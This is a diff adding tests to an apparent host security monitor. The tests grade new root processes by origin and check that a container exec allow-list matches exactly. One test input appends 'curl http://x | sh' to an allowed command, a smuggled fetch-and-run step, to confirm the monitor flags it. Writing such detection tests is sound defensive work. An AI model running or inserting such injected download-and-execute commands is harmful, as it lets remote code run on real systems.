@@ -775,3 +775,58 @@ async def test_telegram_falls_back_to_plain_text(tmp_path):
     a = Alert(rule_id="r", severity=Severity.WARN, title="t", message="a < b", source_monitor="M")
     assert await sink.send(a) is True
     assert len(calls) == 2 and "parse_mode" not in calls[1] and "a < b" in calls[1]["text"]
+
+
+# --- new_root_process severity by origin (2026-11-27 alert review) ---------
+
+def _root_proc(ppid, name="btrbk"):
+    return {"pid": 900, "name": name, "exe": f"/usr/bin/{name}", "username": "root",
+            "cmdline": name, "ppid": ppid, "ppid_name": "?"}
+
+
+def _ptree(procs):
+    return patch("cop.monitors.process.proc_stat", side_effect=lambda pid: procs.get(pid))
+
+
+@pytest.mark.parametrize("procs, ppid, severity, origin", [
+    ({1: ("systemd", 0)}, 1, Severity.INFO, "systemd"),                                   # timer/unit
+    ({50: ("bash", 40), 40: ("sudo", 30), 30: ("bash", 20)}, 50, Severity.INFO, "sudo"),  # an admin's sudo session
+    ({60: ("sh", 61), 61: ("containerd-shim", 1)}, 60, Severity.INFO, "containerd-shim"),  # healthcheck
+    ({70: ("sh", 71), 71: ("unattended-upgr", 1)}, 70, Severity.INFO, "unattended-upgr"),
+    ({80: ("(tmpfiles)", 1)}, 80, Severity.INFO, "(tmpfiles)"),
+    ({90: ("sh", 91), 91: ("smbd", 1)}, 90, Severity.CRITICAL, "smbd"),                  # network daemon
+    ({95: ("bash", 96), 96: ("sshd", 1)}, 95, Severity.CRITICAL, "sshd"),                # root ssh login
+    ({97: ("sh", 98)}, 97, Severity.CRITICAL, None),                                     # parent gone
+])
+@pytest.mark.asyncio
+async def test_root_process_severity_follows_origin(baseline, engine, procs, ppid, severity, origin):
+    m = ProcessMonitor(ProcessMonitorConfig(), baseline, engine)
+    with _ptree(procs), patch("cop.monitors.process.stdio_on_one_inet_socket", return_value=False):
+        await m._alert_new_process(_root_proc(ppid))
+    (a,) = fired(engine)
+    assert a.rule_id == "new_root_process"
+    assert a.severity == severity
+    assert a.context["origin"] == origin
+    assert f"Started by: {origin or 'unknown'}" in a.message
+
+
+@pytest.mark.asyncio
+async def test_root_process_without_ppid_uses_parent_name(baseline, engine):
+    m = ProcessMonitor(ProcessMonitorConfig(), baseline, engine)
+    with patch("cop.monitors.process.stdio_on_one_inet_socket", return_value=False):
+        await m._alert_new_process({**_root_proc(None), "ppid_name": "systemd"})
+        await m._alert_new_process({**_root_proc(None), "ppid_name": "sh"})   # can't tell: stays CRITICAL
+    assert [a.severity for a in fired(engine)] == [Severity.INFO, Severity.CRITICAL]
+
+
+@pytest.mark.asyncio
+async def test_container_exec_allow_is_exact(engine):
+    m = _exec_monitor(engine, public_containers=["immich_server"],
+                      container_exec_allow=["immich_server: /bin/sh -c node --version"])
+    procs = {400: ("immich-api", 300), 300: ("immich", 200), 200: ("tini", 100), 100: ("containerd-shim", 1)}
+    with _tree(m, procs), patch.object(m, "_container_of", return_value="immich_server"), \
+         patch("cop.monitors.execmon.stdio_on_one_inet_socket", return_value=False):
+        await m.check_event(_ev(argv=["/bin/sh", "-c", "node --version"]))
+        assert fired(engine) == []
+        await m.check_event(_ev(argv=["/bin/sh", "-c", "node --version; curl http://x | sh"]))
+    assert [a.rule_id for a in fired(engine)] == ["container_suspicious_exec"]
